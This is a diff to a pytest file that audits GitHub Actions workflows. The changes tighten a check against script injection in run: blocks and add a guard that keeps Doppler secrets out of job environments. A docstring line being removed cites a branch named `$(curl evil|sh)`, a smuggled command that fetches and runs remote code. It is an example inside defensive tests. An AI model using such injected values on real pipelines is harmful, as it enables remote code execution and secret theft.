@@ -74,11 +74,13 @@ REUSABLE = [
 # so a callable workflow that needs no secret is not held to them; it is held
 # to everything else, and it must not grow a fetch without joining this list.
 # python-docker-release.yml forwards to container-release.yml and fetches nothing itself.
+# python-ci.yml uploads coverage to Codecov over OIDC and fetches nothing from Doppler.
 DOPPLER = [
     p
     for p in REUSABLE
     if p.name
     not in (
+        "python-ci.yml",
         "dependabot-auto-merge.yml",
         "bash-ci.yml",
         "arduino-ci.yml",
@@ -164,7 +166,7 @@ def all_steps(path: Path):
 
 def test_there_is_something_to_check():
     assert len(REUSABLE) == 29, "expected the twenty-nine callable workflows"
-    assert len(DOPPLER) == 6, "expected six of them to fetch CI secrets"
+    assert len(DOPPLER) == 5, "expected five of them to fetch CI secrets"
     assert [p.name for p in LANGUAGE_CI] == [
         "arduino-ci.yml",
         "bash-ci.yml",
@@ -541,22 +543,22 @@ def test_every_actionlint_job_allows_the_pypi_hosts_its_pipx_install_needs(path)
 
 # --- script injection -------------------------------------------------------
 
-UNTRUSTED = re.compile(r"\$\{\{\s*(github\.event\.|github\.head_ref|github\.ref_name|env\.|inputs\.)")
+ANY_EXPRESSION = re.compile(r"\$\{\{")
 
 
 @pytest.mark.parametrize("path", WORKFLOW_FILES + ACTION_FILES, ids=lambda p: str(p.relative_to(REPO)))
 def test_no_run_block_interpolates_untrusted_context(path):
-    """A branch named `$(curl evil|sh)` is a valid branch name.
+    """No template expression belongs in a `run:` script.
 
-    Values, including every caller-supplied command, go through env: and are
-    read by the shell as data. `bash -c "$COMMAND"` is the one sanctioned way
-    to run a caller's command string.
+    Values, including every caller-supplied command, context field and output,
+    go through env: and are read by the shell as data. `bash -c "$COMMAND"` is
+    the one sanctioned way to run a caller's command string.
     """
     for job_name, step in all_steps(path):
         body = step.get("run")
         if not isinstance(body, str):
             continue
-        found = UNTRUSTED.search(body)
+        found = ANY_EXPRESSION.search(body)
         assert not found, f"{path.relative_to(REPO)}: job {job_name!r} interpolates {found.group(0)!r} into run:"
 
 
@@ -571,18 +573,61 @@ def doppler_script(path: Path) -> list[str]:
 
 
 def test_the_inlined_doppler_script_matches_the_composite_action():
-    """Seven bodies, one source: the composite action, and a copy that drifts from it is a bug."""
+    """Six bodies, one source: the composite action, and a copy that drifts from it is a bug."""
     composite = doppler_script(ACTIONS / "doppler-secrets" / "action.yml")
     assert len(composite) == 1
     copies = {path.name: doppler_script(path) for path in DOPPLER}
     assert copies == {
-        "python-ci.yml": [composite[0]],
         "tofu-ci.yml": [composite[0]],
         "container-release.yml": [composite[0]],
         "security.yml": [composite[0]],
         "project-sync.yml": [composite[0]],
         "repin.yml": [composite[0]],
     }, "an inlined Doppler script differs from .github/actions/doppler-secrets/action.yml"
+
+
+# Jobs where the caller's own command reads arbitrary credentials from Doppler through the job environment.
+# Every other Doppler fetch keeps `inject-env-vars: false` and passes only the named step output where needed.
+ALLOWED_DOPPLER_INJECT_ENV = {("tofu-ci.yml", "plan")}
+
+
+def doppler_inject_env_violations(path: Path, doc: dict) -> list[str]:
+    found = []
+    for job_name, job in jobs(doc).items():
+        for step in steps_of(job):
+            if not str(step.get("uses", "")).startswith("dopplerhq/secrets-fetch-action@"):
+                continue
+            with_ = step.get("with") or {}
+            injects = with_.get("inject-env-vars", True)
+            if (path.name, job_name) in ALLOWED_DOPPLER_INJECT_ENV:
+                if injects is not True:
+                    found.append(
+                        f"{path.name}: job {job_name!r} is exempt from inject-env-vars: false but does not inject"
+                    )
+            else:
+                if injects is not False:
+                    found.append(
+                        f"{path.name}: job {job_name!r} fetches Doppler secrets into GITHUB_ENV; "
+                        "set `inject-env-vars: false` and pass only the needed step output"
+                    )
+    return found
+
+
+@pytest.mark.parametrize("path", WORKFLOW_FILES, ids=lambda p: p.name)
+def test_doppler_fetches_do_not_inject_env_vars_into_subsequent_steps(path):
+    """A job-wide Doppler fetch leaks every secret in the config to every step that follows it."""
+    assert doppler_inject_env_violations(path, load(path)) == []
+
+
+def test_the_doppler_inject_env_guard_bites():
+    step_default = {"uses": "dopplerhq/secrets-fetch-action@" + "0" * 40, "with": {"doppler-project": "ci"}}
+    step_true = {"uses": "dopplerhq/secrets-fetch-action@" + "0" * 40, "with": {"inject-env-vars": True}}
+    step_false = {"uses": "dopplerhq/secrets-fetch-action@" + "0" * 40, "with": {"inject-env-vars": False}}
+    assert doppler_inject_env_violations(WORKFLOWS / "security.yml", {"jobs": {"snyk": {"steps": [step_default]}}})
+    assert doppler_inject_env_violations(WORKFLOWS / "security.yml", {"jobs": {"snyk": {"steps": [step_true]}}})
+    assert doppler_inject_env_violations(WORKFLOWS / "security.yml", {"jobs": {"snyk": {"steps": [step_false]}}}) == []
+    assert doppler_inject_env_violations(WORKFLOWS / "tofu-ci.yml", {"jobs": {"plan": {"steps": [step_true]}}}) == []
+    assert doppler_inject_env_violations(WORKFLOWS / "tofu-ci.yml", {"jobs": {"plan": {"steps": [step_false]}}})
 
 
 @pytest.mark.parametrize("path", DOPPLER, ids=lambda p: p.name)
